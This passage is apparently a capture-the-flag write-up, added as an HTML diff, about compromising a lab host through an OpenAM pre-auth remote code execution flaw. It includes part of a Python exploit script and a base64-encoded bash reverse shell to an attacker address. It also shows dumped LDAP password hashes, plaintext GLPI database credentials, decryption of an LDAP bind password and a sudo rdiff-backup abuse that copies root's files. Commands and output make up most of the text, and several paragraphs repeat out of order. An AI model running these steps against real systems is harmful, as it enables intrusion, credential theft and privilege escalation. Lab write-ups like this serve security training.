+        description="CVE-2026-33439 OpenAM pre-auth RCE PoC",
+    )
+    parser.add_argument("command", nargs="?", default="id", help="shell command (default: id)")
+    parser.add_argument("--url", required=True, help="vulnerable JATO endpoint URL")
+    parser.add_argument("--timeout", type=float, default=15.0, help="request timeout in seconds")
+    parser.add_argument("--proxy", help="optional HTTP proxy, e.g. http://127.0.0.1:8080")
+    parser.add_argument("--verify-tls", action="store_true", help="verify the target TLS certificate")
+    return parser.parse_args()
+
+
+def main() -> int:
+    args = parse_args()
+    try:
+        return exploit(args.url, args.command, args.timeout, args.proxy, args.verify_tls)
+    except (OSError, ValueError, RuntimeError, urllib.error.URLError) as error:
+        print(f"[-] {error}", file=sys.stderr)
+        return 2
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())</code></pre>
+<p>I checked GLPI’s database configuration and found credentials for its local database. I then queried the LDAP integration settings, which exposed an encrypted bind password and confirmed the SSO server configuration.</p>
+<p>I sent a harmless identity check first to confirm that the endpoint was executing commands as the OpenAM service account. That verified the vulnerability and showed the initial shell context.</p>
+<p>I used the application’s own encryption key and the stored ciphertext to decrypt the LDAP password. This turned the configuration data into a credential I could test for access elsewhere on the machine.</p>
+<pre><code>root in CVE-2026-33439-Python-PoC on  main via 🐍 v3.14.10 
+❯ python3 exploit.py --url https://sso.management.htb/openam/ui/PWResetUserValidation "id"
+[+] HTTP 200 
+uid=996(openam) gid=987(openam) groups=987(openam)</code></pre>
+<p>I checked Owen’s sudo permissions and found that he could run rdiff-backup as root with a restricted read-only path. That specific option combination suggested a way to request a copy of a protected path into a directory I controlled.</p>
+<p>With command execution confirmed, I prepared a listener on my attack machine so I could catch a reverse shell from the target.</p>
+<p>I used the permitted rdiff-backup server mode to copy root’s files into /tmp. With the root backup available locally, I could inspect the protected data and complete the privilege-escalation path.</p>
+<pre><code>nc -lvnp 4444</code></pre>
+<p>THEN BASE 64 ENCODE THIS</p>
+<p>I encoded the reverse-shell command because the exploit takes the command through a request header. Base64 kept the shell syntax intact while it passed through that request.</p>
+<pre><code>root in CVE-2026-33439-Python-PoC on  main via 🐍 v3.14.10 
+❯ echo -n "bash -i >& /dev/tcp/10.10.14.185/4444 0>&1" | base64 -w 0</code></pre>
+<p>I had the target decode and run the command, then waited for the callback. The connection gave me an interactive foothold as the low-privileged OpenAM account.</p>
+<pre><code>root in CVE-2026-33439-Python-PoC on  main via 🐍 v3.14.10 
+❯ python3 exploit.py --url https://sso.management.htb/openam/ui/PWResetUserValidation "echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4xODUvNDQ0NCAwPiYx  | base64 -d | bash"
+
+
+WAIT A SECOND AND THEN BOOM
+
+
+root in /home/yoinkas 
+❯ nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [10.10.14.185] from (UNKNOWN) [10.129.187.101] 57370
+bash: cannot set terminal process group (1695): Inappropriate ioctl for device
+bash: no job control in this shell
+openam@management:/$</code></pre>
+<p>From the foothold, I searched the OpenAM database files for directory user records and password-related data. This was useful for finding how the application stored its LDAP configuration and credentials.</p>
+<pre><code>openam@management:~/config/opends/db/userRoot$ strings 00000000.jdb | grep -i -E "userPassword|password:|pwd|uid=" | head -n 50
+(target="ldap:///dc=management,dc=htb")(targetattr != "userPassword")(version 3.0; acl "OpenSSO-FAM Services anonymous access"; deny (all) userdn = "ldap:///anyone";)
+(target="ldap:///dc=management,dc=htb")(targetattr != "userPassword")(version 3.0; acl "OpenSSO-FAM Services anonymous access"; deny (all) userdn = "ldap:///anyone";)
+                        &lt;Value&gt;Organization Help Desk Admin|Organization Help Desk Admin Description|ORGANIZATION:aci: (target=&amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ORGANIZATION&amp;quot;)(targetfilter=(!(|(nsroledn=cn=Top-level Help Desk Admin Role,dc=management,dc=htb)(nsroledn=cn=Organization Admin Role,ORGANIZATION))))(targetattr = &amp;quot;*&amp;quot;) (version 3.0; acl &amp;quot;Organization Help Desk Admin access allow&amp;quot;; allow (read,search) roledn = &amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ROLENAME&amp;quot;;)##ORGANIZATION:aci: (target=&amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ORGANIZATION&amp;quot;)(targetfilter=(!(|(nsroledn=cn=Organization Admin Role,ORGANIZATION))))(targetattr = &amp;quot;userPassword&amp;quot;) (version 3.0; acl &amp;quot;Organization Help Desk Admin access allow&amp;quot;; allow (write) roledn = &amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ROLENAME&amp;quot;;)&lt;/Value&gt;
+                        &lt;Value&gt;Organization Help Desk Admin|Organization Help Desk Admin Description|ORGANIZATION:aci: (target=&amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ORGANIZATION&amp;quot;)(targetfilter=(!(|(nsroledn=cn=Top-level Help Desk Admin Role,dc=management,dc=htb)(nsroledn=cn=Organization Admin Role,ORGANIZATION))))(targetattr = &amp;quot;*&amp;quot;) (version 3.0; acl &amp;quot;S1IS Organization Help Desk Admin Role access allow&amp;quot;; allow (read,search) roledn = &amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ROLENAME&amp;quot;;)##ORGANIZATION:aci: (target=&amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ORGANIZATION&amp;quot;)(targetfilter=(!(|(nsroledn=cn=Organization Admin Role,ORGANIZATION))))(targetattr = &amp;quot;userPassword&amp;quot;) (version 3.0; acl &amp;quot;S1IS Organization Help Desk Admin Role access allow&amp;quot;; allow (write) roledn = &amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ROLENAME&amp;quot;;)&lt;/Value&gt;
+                        &lt;Value&gt;Container Help Desk Admin|Container Help Desk Admin Description|ORGANIZATION:aci: (target=&amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ORGANIZATION&amp;quot;)(targetfilter=(!(|(nsroledn=cn=Top-level Help Desk Admin Role,dc=management,dc=htb)(nsroledn=cn=Container Admin Role,ORGANIZATION))))(targetattr = &amp;quot;*&amp;quot;) (version 3.0; acl &amp;quot;Container Help Desk Admin Role access allow&amp;quot;; allow (read,search) roledn = &amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ROLENAME&amp;quot;;)##ORGANIZATION:aci: (target=&amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ORGANIZATION&amp;quot;)(targetfilter=(!(|(nsroledn=cn=Container Admin Role,ORGANIZATION))))(targetattr = &amp;quot;userPassword&amp;quot;) (version 3.0; acl &amp;quot;Container Help Desk Admin Role access allow&amp;quot;; allow (write) roledn = &amp;quot;ldap:&amp;#47;&amp;#47;&amp;#47;ROLENAME&amp;quot;;)&lt;/Value&gt;
+                        &lt;Value&gt;com.sun.identity.common.AMUserPasswordValidationPlugin&lt;/Value&gt;
+                        &lt;AttributeSchema cosQualifier="default"  i18nKey="password"  isSearchable="no"  listOrder="natural"  name="userPassword"  order="9900"  syntax="password"  type="single" &gt;&lt;/AttributeSchema&gt;
+                            &lt;Value&gt;userPassword&lt;/Value&gt;
+                            &lt;Value&gt;userPassword&lt;/Value&gt;
+                            &lt;Value&gt;userPassword&lt;/Value&gt;
+                            &lt;Value&gt;userPassword&lt;/Value&gt;
+                            &lt;Value&gt;userPassword=unicodePwd&lt;/Value&gt;
+                            &lt;Value&gt;unicodePwd&lt;/Value&gt;
+                            &lt;Value&gt;userpassword&lt;/Value&gt;
+                            &lt;Value&gt;userPassword=unicodePwd&lt;/Value&gt;
+                            &lt;Value&gt;unicodePwd&lt;/Value&gt;
+                            &lt;Value&gt;userpassword&lt;/Value&gt;
+                            &lt;Value&gt;userPassword&lt;/Value&gt;
+                            &lt;Value&gt;userPassword&lt;/Value&gt;
+                            &lt;Value&gt;userpassword&lt;/Value&gt;
+                    &lt;AttributeSchema any="required"  cosQualifier="default"  i18nKey="a4105"  isSearchable="no"  listOrder="natural"  name="sun-opensso-database-UserPasswordAttr"  order="8100"  syntax="string"  type="single"  validator="RequiredValueValidator" &gt;
+                            &lt;Value&gt;userpassword&lt;/Value&gt;
+inetUserStatus=ActiveIuserPassword=AQIC283QQfqYTPk7zuef7dpg88yTNGf5qYDzLEm3vsRkjeXRgQ00HJD3FQ==
+dn=uid=amAdmin,ou=people,
+6dn=uid=amadmin,ou=people,
+6=uid=a
+6n=uid=
+        n=uid=
+        =uid=a
+6uid=am
+inetUserStatus=ActiveIuserPassword=AQIC283QQfqYTPk7zuef7dpg88yTNGf5qYDzLEm3vsRkjeXRgQ00HJD3FQ==
+IuserPassword=<span class="important-text"><span class="important-text"><span class="important-text"><font color="#000000">AQIC283QQfqYTPnoaf0PGhgFZfu1fhR25D3B2xFDwqktOZPINiU1IvWqog</font></span></span></span>==
+dn=uid=anonymous,ou=people,
+8dn=uid=anonymous,ou=people,
+=uid=a&gt;
+n=uid=
+8uid=an
+IuserPassword=AQIC283QQfqYTPmApcqG1f6KXyMhohmchooEseIOHdqC9s+H9BQTteDNFQ==
+        uid=am
+        uid=an
+n=uid=
+                &lt;AttributeSchema any="required"  cosQualifier="default"  i18nKey="u105"  isSearchable="no"  listOrder="natural"  name="userpassword"  order="800"  syntax="password"  type="single"  validator="RequiredValueValidator" &gt;
+                &lt;AttributeSchema any="display"  cosQualifier="default"  i18nKey="u1051"  isSearchable="no"  listOrder="natural"  name="ChangePassword"  order="900"  propertiesViewBeanURL="../user/UMChangeUserPassword"  syntax="string"  type="single"  uitype="link" &gt;
+                &lt;AttributeSchema any="display"  cosQualifier="default"  i18nKey="u120"  isSearchable="no"  listOrder="natural"  name="iplanet-am-user-password-reset-options"  order="2100"  propertiesViewBeanURL="../user/UMUserPasswordResetOptions"  syntax="xml"  type="single"  uitype="link" &gt;
+                &lt;AttributeSchema any="required|display"  cosQualifier="default"  i18nKey="u102"  isSearchable="no"  listOrder="natural"  name="userpassword"  order="100"  syntax="password"  type="single"  validator="RequiredValueValidator" &gt;
+                &lt;AttributeSchema cosQualifier="default"  i18nKey="a505"  isSearchable="no"  listOrder="natural"  name="sunAMAuthHOTPSMTPUserPassword"  order="600"  resourceName="smtpUserPassword"  syntax="password"  type="single" &gt;
+                    &lt;AttributeSchema cosQualifier="default"  i18nKey="a505"  isSearchable="no"  listOrder="natural"  name="sunAMAuthHOTPSMTPUserPassword"  order="600"  resourceName="smtpUserPassword"  syntax="password"  type="single" &gt;
+                    &lt;AttributeSchema cosQualifier="default"  i18nKey="a700"  isSearchable="no"  listOrder="natural"  name="userpassword"  order="23000"  syntax="password"  type="single"  validator="RequiredValueValidator" &gt;
+                    &lt;AttributeSchema cosQualifier="default"  i18nKey="a100"  isSearchable="no"  listOrder="natural"  name="userpassword"  order="100"  syntax="password"  type="single"  validator="RequiredValueValidator" &gt;
+                    &lt;AttributeSchema cosQualifier="default"  i18nKey="a100"  isSearchable="no"  listOrder="natural"  name="userpassword"  order="100"  syntax="password"  type="single"  validator="RequiredValueValidator" &gt;
+grep: write error: Broken pipe
+<div><br></div></code></pre>
+<p>I checked GLPI’s database configuration and found credentials for its local database. I then queried the LDAP integration settings, which exposed an encrypted bind password and confirmed the SSO server configuration.</p>
+<pre><code>openam@management:/tmp$ cat /opt/glpi/config/config_db.php
+<?php
+class DB extends DBmysql {
+   public $dbhost = '127.0.0.1';
+   public $dbuser = 'glpi';
+   public $dbpassword = '8rhu0L6Pw4Y7';
+   public $dbdefault = 'glpidb';
+   public $use_utf8mb4 = true;
+   public $allow_datetime = false;
+   public $allow_signed_keys = false;
+}
+openam@management:/tmp$ mysql -u glpi -p'8rhu0L6Pw4Y7' -h 127.0.0.1 glpidb -e "SELECT * FROM glpi_authldaps\G"
+*************************** 1. row ***************************
+                       id: 1
+                     name: Management Directory
+                     host: sso.management.htb
+                   basedn: dc=management,dc=htb
+                   rootdn: cn=svc-glpi,ou=services,dc=management,dc=htb
+                     port: 389
+                condition: NULL
+              login_field: uid
+               sync_field: uid
+                  use_tls: 0
+              group_field: NULL
+          group_condition: NULL
+        group_search_type: 0
+       group_member_field: NULL
+             email1_field: NULL
+           realname_field: NULL
+          firstname_field: NULL
+              phone_field: NULL
+             phone2_field: NULL
+             mobile_field: NULL
+            comment_field: NULL
+                   use_dn: 1
+              time_offset: 0
+             deref_option: 0
+              title_field: NULL
+           category_field: NULL
+           language_field: NULL
+                 date_mod: 2026-06-02 01:25:41
+                  comment: Primary directory bind used to synchronise managed client accounts.
+               is_default: 0
+                is_active: 1
+            rootdn_passwd: avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==
+registration_number_field: NULL
+             email2_field: NULL
+             email3_field: NULL
+             email4_field: NULL
+           location_field: NULL
+        responsible_field: NULL
+                 pagesize: 0
+            ldap_maxlimit: 0
+     can_support_pagesize: 0
+            picture_field: NULL
+         begin_date_field: NULL
+           end_date_field: NULL
+            date_creation: 2026-06-02 01:25:41
+         inventory_domain: NULL
+             tls_certfile: NULL
+              tls_keyfile: NULL
+                 use_bind: 1
+                  timeout: 10
+              tls_version: NULL
+openam@management:/tmp$</code></pre>
+<p>I used the application’s own encryption key and the stored ciphertext to decrypt the LDAP password. This turned the configuration data into a credential I could test for access elsewhere on the machine.</p>
+<pre><code>openam@management:/tmp$ php -r "
+> \$key = file_get_contents('/opt/glpi/config/glpicrypt.key');
+> \$ciphertext = base64_decode('avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==');
+> \$nonce = substr(\$ciphertext, 0, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+> \$data  = substr(\$ciphertext, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+> \$plain = sodium_crypto_aead_xchacha20poly1305_ietf_decrypt(\$data, \$nonce, \$nonce, \$key);
+> echo \$plain . PHP_EOL;
+> "
+
+WpczC40GhTbk</code></pre>
+<p>I checked Owen’s sudo permissions and found that he could run rdiff-backup as root with a restricted read-only path. That specific option combination suggested a way to request a copy of a protected path into a directory I controlled.</p>
+<pre><code>owen@management:~$ sudo -l
+Matching Defaults entries for owen on management:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin, use_pty
+
+User owen may run the following commands on management:
+    (root) NOPASSWD: /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only *
+owen@management:~$</code></pre>
+<p>I used the permitted rdiff-backup server mode to copy root’s files into /tmp. With the root backup available locally, I could inspect the protected data and complete the privilege-escalation path.</p>
+<pre><code>owen@management:~$ rdiff-backup --remote-schema "sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path %s" backup /::/root /tmp/root_backup
+WARNING: this command line interface is deprecated and will disappear, start using the new one as described with '--new --help'.
+WARNING: Server will be called with deprecated command line interface to guarantee compatibility. It might lead to a deprecation warning from newer rdiff-backup versions. Use '--api-version 201' (or higher) to avoid it.
+NOTE: Starting mirror from source path /root to destination path /tmp/root_backup
+owen@management:~$ rdiff-backup --remote-schema "sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path %s" backup /::/root/.ssh /tmp/root_ssh
+cat /tmp/root_ssh/id_rsa
+WARNING: this command line interface is deprecated and will disappear, start using the new one as described with '--new --help'.
+WARNING: Server will be called with deprecated command line interface to guarantee compatibility. It might lead to a deprecation warning from newer rdiff-backup versions. Use '--api-version 201' (or higher) to avoid it.
+NOTE: Starting mirror from source path /root/.ssh to destination path /tmp/root_ssh
+cat: /tmp/root_ssh/id_rsa: No such file or directory
+owen@management:~$ ls -la /tmp/root_backup
+total 44
+drwx------  7 owen owen 4096 Nov 29 16:12 .
+drwxrwxrwt 19 root root 4096 Nov 29 17:22 ..
+lrwxrwxrwx  1 owen owen    9 Nov 29 17:22 .bash_history -> /dev/null
+-rw-r--r--  1 owen owen 3106 Apr 22  2024 .bashrc
+drwx------  3 owen owen 4096 Sep  7 11:41 .cache
+drwx------  3 owen owen 4096 Sep  7 11:41 .config
+drwxr-xr-x  3 owen owen 4096 Sep  7 11:41 .local
+-rw-r--r--  1 owen owen  161 Apr 22  2024 .profile
+drwx------  3 owen owen 4096 Nov 29 17:22 rdiff-backup-data
+-rw-r-----  1 owen owen   33 Nov 29 16:12 root.txt
+drwx------  2 owen owen 4096 Sep  7 11:41 .ssh
+-rw-r--r--  1 owen owen  177 Sep  7 11:06 .wget-hsts
+owen@management:~$ cat /tmp/root_backup/root.txt
+08844bc5bb2f096bc67a7a6afc6456b6
+owen@management:~$</code></pre></article></section></main><footer class="site-footer"><div class="container"><p>Yoinked by Yoinkas | Security writeups</p></div></footer></body></html>
